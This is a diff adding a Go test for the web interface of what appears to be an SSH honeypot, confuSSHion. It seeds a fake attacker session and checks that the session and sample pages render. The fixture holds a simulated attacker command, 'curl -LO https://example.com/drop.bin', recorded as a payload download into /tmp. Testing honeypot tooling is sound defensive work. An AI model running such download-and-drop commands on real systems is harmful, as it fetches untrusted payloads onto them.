@@ -1,0 +1,108 @@
+package ui
+
+import (
+	"net/http"
+	"net/http/httptest"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/tstromberg/confuSSHion/pkg/store"
+)
+
+func TestUIRoutes(t *testing.T) {
+	ctx := t.Context()
+	st, err := store.Open(ctx, "")
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer func() {
+		if err := st.Close(); err != nil {
+			t.Error(err)
+		}
+	}()
+
+	now := time.Date(2026, 12, 4, 15, 0, 0, 0, time.UTC)
+	if err := st.SaveSession(ctx, &store.Session{
+		SID:        "abc123",
+		Env:        "solaris11",
+		Hostname:   "t4-gw01",
+		OS:         "Oracle Solaris 11.2 SPARC",
+		Arch:       "sun4v",
+		User:       "root",
+		AuthMethod: "password",
+		RemoteAddr: "203.0.113.5:1234",
+		RemoteIP:   "203.0.113.5",
+		LocalAddr:  "10.0.0.1:2222",
+		StartTime:  now,
+		EndTime:    now.Add(10 * time.Second),
+	}); err != nil {
+		t.Fatal(err)
+	}
+	if err := st.AppendEvent(ctx, &store.Event{SID: "abc123", TS: now, Kind: "cmd", Input: "uname -a", Output: "SunOS\n"}); err != nil {
+		t.Fatal(err)
+	}
+	digest, _, err := st.PutBlob(ctx, []byte("dropped sample payload longer than 32 bytes"), now)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := st.RecordSampleRef(ctx, &store.SampleRef{
+		SHA256:  digest,
+		SID:     "abc123",
+		TS:      now,
+		Op:      "write",
+		Path:    "/tmp/drop.bin",
+		Command: "curl -LO https://example.com/drop.bin",
+	}); err != nil {
+		t.Fatal(err)
+	}
+	if err := st.RecordSampleRef(ctx, &store.SampleRef{
+		SHA256:  digest,
+		SID:     "abc123",
+		TS:      now.Add(time.Second),
+		Op:      "read",
+		Path:    "/tmp/drop.bin",
+		Command: "file /tmp/drop.bin",
+	}); err != nil {
+		t.Fatal(err)
+	}
+
+	srv, err := NewServer(st, "127.0.0.1", 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	handler := srv.Handler()
+
+	checks := map[string][]string{
+		"/": {"abc123"},
+		"/session/abc123": {
+			"uname -a",
+			"SunOS",
+			"Samples Referenced",
+			"https://sha256.is/",
+			"curl -LO https://example.com/drop.bin",
+			"file /tmp/drop.bin",
+		},
+		"/samples": {
+			"Captured Samples",
+			"https://sha256.is/",
+			"/session/abc123",
+			"curl -LO https://example.com/drop.bin",
+			"file /tmp/drop.bin",
+		},
+	}
+	for path, wants := range checks {
+		rec := httptest.NewRecorder()
+		req := httptest.NewRequest(http.MethodGet, path, http.NoBody)
+		handler.ServeHTTP(rec, req)
+		if rec.Code != http.StatusOK {
+			t.Errorf("GET %s = %d, want 200", path, rec.Code)
+			continue
+		}
+		for _, want := range wants {
+			if !strings.Contains(rec.Body.String(), want) {
+				t.Errorf("GET %s body missing %q\nbody=%s", path, want, rec.Body.String())
+			}
+		}
+	}
+}
